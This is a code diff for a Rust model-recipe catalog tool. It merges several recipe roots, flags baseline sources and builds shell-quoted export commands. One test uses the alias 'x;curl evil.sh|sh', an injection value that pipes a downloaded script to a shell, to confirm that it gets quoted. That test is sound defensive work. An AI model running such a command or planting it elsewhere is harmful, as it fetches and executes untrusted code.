@@ -1083,46 +1083,56 @@ pub fn parse_recipe_folder(files: &BTreeMap<String, String>) -> Vec<RawRecipeEnt
 
 // ---- Fetching from local checkout or GitHub ----------------------------------------------------
 
-fn find_recipes_root(base: &Path) -> Option<PathBuf> {
-    for rel in [
+fn find_recipes_roots(base: &Path) -> Vec<PathBuf> {
+    [
         "hyperflare_recipes/recipes",
         "hyperflare_diffusion_recipes/recipes",
         "ignition/recipes",
         "recipes",
-    ] {
-        let cand = base.join(rel);
-        if cand.is_dir() {
-            return Some(cand);
-        }
-    }
-    None
+    ]
+    .into_iter()
+    .map(|rel| base.join(rel))
+    .filter(|cand| cand.is_dir())
+    .collect()
 }
 
 fn load_source_local(base: &Path) -> Result<Vec<RawRecipeEntry>, String> {
-    let root = find_recipes_root(base)
-        .ok_or_else(|| format!("no recipes directory found under {}", base.display()))?;
+    let roots = find_recipes_roots(base);
+    if roots.is_empty() {
+        return Err(format!(
+            "no recipes directory found under {}",
+            base.display()
+        ));
+    }
     let mut entries = Vec::new();
-    let mut dirs: Vec<PathBuf> = fs::read_dir(&root)
-        .map_err(|e| format!("cannot read {}: {e}", root.display()))?
-        .flatten()
-        .map(|e| e.path())
-        .filter(|p| p.is_dir())
-        .collect();
-    dirs.sort();
-    for dir in dirs {
-        let mut files = BTreeMap::new();
-        if let Ok(read) = fs::read_dir(&dir) {
-            for item in read.flatten() {
-                let p = item.path();
-                if p.extension().and_then(|e| e.to_str()) == Some("py")
-                    && let Some(fname) = p.file_name().and_then(|s| s.to_str())
-                    && let Ok(text) = fs::read_to_string(&p)
-                {
-                    files.insert(fname.to_owned(), text);
+    let mut seen: std::collections::HashSet<(String, String)> = std::collections::HashSet::new();
+    for root in roots {
+        let mut dirs: Vec<PathBuf> = fs::read_dir(&root)
+            .map_err(|e| format!("cannot read {}: {e}", root.display()))?
+            .flatten()
+            .map(|e| e.path())
+            .filter(|p| p.is_dir())
+            .collect();
+        dirs.sort();
+        for dir in dirs {
+            let mut files = BTreeMap::new();
+            if let Ok(read) = fs::read_dir(&dir) {
+                for item in read.flatten() {
+                    let p = item.path();
+                    if p.extension().and_then(|e| e.to_str()) == Some("py")
+                        && let Some(fname) = p.file_name().and_then(|s| s.to_str())
+                        && let Ok(text) = fs::read_to_string(&p)
+                    {
+                        files.insert(fname.to_owned(), text);
+                    }
+                }
+            }
+            for entry in parse_recipe_folder(&files) {
+                if seen.insert((entry.recipe.clone(), entry.alias.clone())) {
+                    entries.push(entry);
                 }
             }
         }
-        entries.extend(parse_recipe_folder(&files));
     }
     Ok(entries)
 }
@@ -1273,17 +1283,15 @@ async fn fetch_source(src: &RecipeSourceConfig) -> Result<Vec<RawRecipeEntry>, S
     load_source_github(repo, &src.branch).await
 }
 
-/// Diff fork recipes against the baseline `"main"` source so forks surface new recipes
-/// (`fork_new`) and changed revisions/repos (`fork_override`) without duplicating unchanged main
-/// entries.
-fn diff_sources(sources: Vec<(String, Vec<RawRecipeEntry>)>) -> Vec<DiffedEntry> {
+/// Diff fork recipes against baseline sources so forks surface new recipes (`fork_new`) and
+/// changed revisions/repos (`fork_override`) without duplicating unchanged baseline entries.
+fn diff_sources(sources: Vec<(String, Option<bool>, Vec<RawRecipeEntry>)>) -> Vec<DiffedEntry> {
     let mut out = Vec::new();
     let mut baseline: HashMap<(String, String), (String, String)> = HashMap::new();
 
-    for (idx, (source_name, entries)) in sources.into_iter().enumerate() {
-        let is_main = idx == 0
-            || source_name.eq_ignore_ascii_case("main")
-            || source_name.eq_ignore_ascii_case("diffusion");
+    for (idx, (source_name, explicit_baseline, entries)) in sources.into_iter().enumerate() {
+        let is_main = explicit_baseline
+            .unwrap_or_else(|| idx == 0 || source_name.eq_ignore_ascii_case("main"));
         for entry in entries {
             let key = (entry.recipe.clone(), entry.alias.clone());
             if is_main {
@@ -1622,21 +1630,7 @@ fn materialize_catalog(cfg: &CatalogConfig, fetched: &CachedFetch) -> CatalogRes
             ("not_downloaded", None, None)
         };
 
-        let export_command = e.modality.as_deref().and_then(|m| {
-            if matches!(m, "diffusion" | "omni") {
-                let min_tp = e.tp_sizes.iter().copied().min().unwrap_or(1).clamp(1, 8);
-                let gpus = (0..min_tp)
-                    .map(|i| i.to_string())
-                    .collect::<Vec<_>>()
-                    .join(",");
-                Some(format!(
-                    "ignition-diffusion export {} --gpus {gpus}",
-                    e.alias
-                ))
-            } else {
-                None
-            }
-        });
+        let export_command = format_diffusion_export_command(e);
 
         recipes.push(RecipeCatalogItem {
             recipe: e.recipe.clone(),
@@ -1711,7 +1705,7 @@ pub async fn get_recipe_catalog(app: &App, force_refresh: bool) -> CatalogRespon
                     recipe_count: list.len(),
                     error: None,
                 });
-                raw_by_source.push((src.name.clone(), list));
+                raw_by_source.push((src.name.clone(), src.baseline, list));
             }
             Err(err) => {
                 source_statuses.push(SourceStatus {
@@ -3108,23 +3102,25 @@ fn infer_core_repo_modality(
     tags: &[String],
 ) -> Option<String> {
     let tag_lc: Vec<String> = tags.iter().map(|t| t.to_ascii_lowercase()).collect();
-    if tag_lc
-        .iter()
-        .any(|t| matches!(t.as_str(), "omni" | "any-to-any" | "multimodal-omni"))
-    {
+    if tag_lc.iter().any(|t| {
+        matches!(
+            t.as_str(),
+            "omni" | "any-to-any" | "multimodal-omni" | "cosmos3_omni"
+        )
+    }) {
+        return Some("omni".to_owned());
+    }
+    let combined = format!("{} {}", repo, base_model.unwrap_or_default()).to_ascii_lowercase();
+    if combined.contains("cosmos3-super") || combined.contains("-omni") {
         return Some("omni".to_owned());
     }
     if tag_lc.iter().any(|t| {
         matches!(
             t.as_str(),
-            "text-to-image" | "image-to-image" | "text-to-video" | "diffusers" | "diffusion"
+            "text-to-image" | "image-to-image" | "text-to-video" | "diffusion"
         )
     }) {
         return Some("diffusion".to_owned());
-    }
-    let combined = format!("{} {}", repo, base_model.unwrap_or_default()).to_ascii_lowercase();
-    if combined.contains("cosmos3-super") || combined.contains("-omni") {
-        return Some("omni".to_owned());
     }
     if [
         "z-image",
@@ -3139,6 +3135,52 @@ fn infer_core_repo_modality(
         return Some("diffusion".to_owned());
     }
     None
+}
+
+fn format_diffusion_export_command(e: &RawRecipeEntry) -> Option<String> {
+    let modality = e.modality.as_deref()?;
+    if !matches!(modality, "diffusion" | "omni") {
+        return None;
+    }
+    let alias = e.alias.trim();
+    if alias.is_empty() || alias.bytes().any(|b| b < 0x20 || b == 0x7f) {
+        return None;
+    }
+    // `ignition-diffusion export --gpus` targets local GPUs on a single host; only synthesize a
+    // ready-to-run single-GPU command when the recipe supports TP1 (multi-rank recipes such as
+    // `minimax-h3-image` declare `ranks={2,4,8}` even when multi-rank capture is unsupported).
+    if !e.tp_sizes.contains(&1) {
+        return None;
+    }
+    Some(crate::maint::shell_join(&[
+        "ignition-diffusion".to_owned(),
+        "export".to_owned(),
+        alias.to_owned(),
+        "--gpus".to_owned(),
+        "0".to_owned(),
+    ]))
+}
+
+/// Prefer the cached recipe catalog's modality when a FLARE core repo matches a known recipe's
+/// source `repository` (case-insensitive), keeping Recipes and Cores badges consistent.
+fn apply_recipe_modality(entry: &mut CoreRepoEntry, cached: Option<&CachedFetch>) {
+    let Some(fetched) = cached else {
+        return;
+    };
+    let mut keys: Vec<String> = vec![entry.repository.to_ascii_lowercase()];
+    if let Some(bm) = &entry.base_model {
+        keys.push(bm.to_ascii_lowercase());
+    }
+    for d in &fetched.diffed {
+        let Some(ref modality) = d.entry.modality else {
+            continue;
+        };
+        let rec_repo = d.entry.repository.to_ascii_lowercase();
+        if keys.iter().any(|k| k == &rec_repo) {
+            entry.modality = Some(modality.clone());
+            return;
+        }
+    }
 }
 
 #[derive(Clone, Debug, Default, Serialize, Deserialize, PartialEq)]
@@ -3372,6 +3414,9 @@ pub async fn inspect_hf_core_repo(app: &App, raw_url: &str) -> Result<Value, Cat
     )
     .await
     .map_err(CatalogError::Internal)?;
+
+    let cached_recipes = app.catalog.cache.lock().await.clone();
+    apply_recipe_modality(&mut entry, cached_recipes.as_ref());
 
     let orbit_cores = app.cores().await.ok();
     let orbit_ls = app.ls().await.ok();
@@ -4574,6 +4619,7 @@ pub async fn get_core_catalog(app: &App, force_refresh: bool) -> CoreCatalogResp
             .unwrap_or_default()
     };
     let ttl = Duration::from_secs(app.config.catalog.cache_ttl_seconds.max(60));
+    let cached_recipes = app.catalog.cache.lock().await.clone();
 
     let orbit_cores = app.cores().await.ok();
     let orbit_ls = app.ls().await.ok();
@@ -4613,6 +4659,7 @@ pub async fn get_core_catalog(app: &App, force_refresh: bool) -> CoreCatalogResp
             .await
             .unwrap_or_default();
             for entry in &mut repos {
+                apply_recipe_modality(entry, cached_recipes.as_ref());
                 annotate_cached_nodes(entry, orbit_cores.as_deref(), orbit_ls.as_deref());
             }
             return CoreCatalogResponse {
@@ -4745,7 +4792,9 @@ pub async fn get_core_catalog(app: &App, force_refresh: bool) -> CoreCatalogResp
         *app.catalog.core_cache.lock().await = Some(cached);
     }
 
+    let cached_recipes = app.catalog.cache.lock().await.clone();
     for entry in &mut repos {
+        apply_recipe_modality(entry, cached_recipes.as_ref());
         annotate_cached_nodes(entry, orbit_cores.as_deref(), orbit_ls.as_deref());
     }
 
@@ -5950,8 +5999,16 @@ RECIPE = Recipe(
         fork_new.alias = "custom-v1".into();
 
         let diffed = diff_sources(vec![
-            ("main".into(), vec![qwen[0].clone(), ds[0].clone()]),
-            ("jmni".into(), vec![ds[0].clone(), fork_override, fork_new]),
+            (
+                "main".into(),
+                Some(true),
+                vec![qwen[0].clone(), ds[0].clone()],
+            ),
+            (
+                "jmni".into(),
+                None,
+                vec![ds[0].clone(), fork_override, fork_new],
+            ),
         ]);
         assert_eq!(diffed.len(), 4);
         assert_eq!(diffed[0].source_kind, "main");
@@ -6777,27 +6834,72 @@ RECIPE = Recipe(
         )
         .unwrap();
 
-        assert_eq!(
-            find_recipes_root(&root),
-            Some(root.join("hyperflare_diffusion_recipes/recipes"))
-        );
-        let parsed = load_source_local(&root).expect("load hyperflare-diffusion-recipes");
-        assert_eq!(parsed.len(), 2);
+        // Also place an LLM recipe under `hyperflare_recipes/recipes/` to confirm a checkout
+        // vendoring both packages discovers every root rather than dropping diffusion recipes.
+        let llm_dir = root.join("hyperflare_recipes/recipes/demo_llm");
+        fs::create_dir_all(&llm_dir).unwrap();
+        fs::write(
+            llm_dir.join("recipe.py"),
+            r#"
+RECIPE = Recipe(
+    name="demo_llm",
+    served_model_name="Demo-LLM",
+    checkpoints=(
+        Checkpoint(
+            alias="demo-llm",
+            repository="org/Demo-LLM",
+            revision="1111111111111111111111111111111111111111",
+            stored_bytes=1_000_000,
+        ),
+    ),
+    context=8192,
+    ranks=MappingProxyType({1: RankCosts()}),
+)
+"#,
+        )
+        .unwrap();
+
+        let roots = find_recipes_roots(&root);
+        assert_eq!(roots.len(), 2);
+        assert!(roots.contains(&root.join("hyperflare_recipes/recipes")));
+        assert!(roots.contains(&root.join("hyperflare_diffusion_recipes/recipes")));
+        let parsed = load_source_local(&root).expect("load both recipe roots");
+        assert_eq!(parsed.len(), 3);
 
         let z = parsed.iter().find(|e| e.alias == "z-image-turbo").unwrap();
         assert_eq!(z.modality.as_deref(), Some("diffusion"));
         assert_eq!(z.stored_bytes, Some(32_832_339_790));
         assert_eq!(z.tp_sizes, vec![1]);
+        assert_eq!(
+            format_diffusion_export_command(z).as_deref(),
+            Some("ignition-diffusion export z-image-turbo --gpus 0")
+        );
 
         let c = parsed.iter().find(|e| e.alias == "cosmos3-super").unwrap();
         assert_eq!(c.modality.as_deref(), Some("omni"));
         assert_eq!(c.tp_sizes, vec![1]);
 
-        // Both "main" and "diffusion" act as official baselines in diff_sources.
+        // Multi-GPU-only diffusion recipes (like minimax-h3-image with ranks={2,4,8}) do not
+        // synthesize a misleading single-host `--gpus 0,1` command, and metacharacters in
+        // fork-controlled aliases are shell-quoted.
+        let mut multi_gpu = z.clone();
+        multi_gpu.alias = "minimax-h3-image".into();
+        multi_gpu.tp_sizes = vec![2, 4, 8];
+        assert_eq!(format_diffusion_export_command(&multi_gpu), None);
+
+        let mut tricky = z.clone();
+        tricky.alias = "x;curl evil.sh|sh".into();
+        assert_eq!(
+            format_diffusion_export_command(&tricky).as_deref(),
+            Some("ignition-diffusion export 'x;curl evil.sh|sh' --gpus 0")
+        );
+
+        // Explicit `baseline: Some(true)` marks official sources; an operator fork named
+        // `"diffusion"` without `baseline: Some(true)` still diffs against the baseline.
         let diffed = diff_sources(vec![
-            ("main".into(), vec![]),
-            ("diffusion".into(), vec![z.clone()]),
-            ("my-fork".into(), vec![z.clone(), c.clone()]),
+            ("main".into(), Some(true), vec![]),
+            ("diffusion".into(), Some(true), vec![z.clone()]),
+            ("my-fork".into(), None, vec![z.clone(), c.clone()]),
         ]);
         assert_eq!(diffed.len(), 2);
         assert_eq!(diffed[0].source_kind, "main");
@@ -6805,7 +6907,14 @@ RECIPE = Recipe(
         assert_eq!(diffed[1].source_kind, "fork_new");
         assert_eq!(diffed[1].entry.alias, "cosmos3-super");
 
-        // Core repo modality inference from HF tags and repo/base_model names.
+        let fork_named_diff = diff_sources(vec![
+            ("main".into(), Some(true), vec![z.clone()]),
+            ("diffusion".into(), None, vec![z.clone(), c.clone()]),
+        ]);
+        assert_eq!(fork_named_diff.len(), 2);
+        assert_eq!(fork_named_diff[1].source_kind, "fork_new");
+
+        // Core repo modality inference: omni outranks generic `diffusers` / `text-to-image` tags.
         assert_eq!(
             infer_core_repo_modality("local-inference-lab/Z-Image-Turbo-FLARE", None, &[]),
             Some("diffusion".into())
@@ -6814,13 +6923,21 @@ RECIPE = Recipe(
             infer_core_repo_modality(
                 "local-inference-lab/Cosmos3-Super-FLARE",
                 Some("nvidia/Cosmos3-Super"),
-                &[]
+                &[
+                    "diffusers".into(),
+                    "sglang-diffusion".into(),
+                    "text-to-image".into(),
+                ]
             ),
             Some("omni".into())
         );
         assert_eq!(
             infer_core_repo_modality("org/Custom-FLARE", None, &["text-to-image".into()]),
             Some("diffusion".into())
+        );
+        assert_eq!(
+            infer_core_repo_modality("org/Plain-Diffusers-Wrapper", None, &["diffusers".into()]),
+            None
         );
         assert_eq!(
             infer_core_repo_modality(
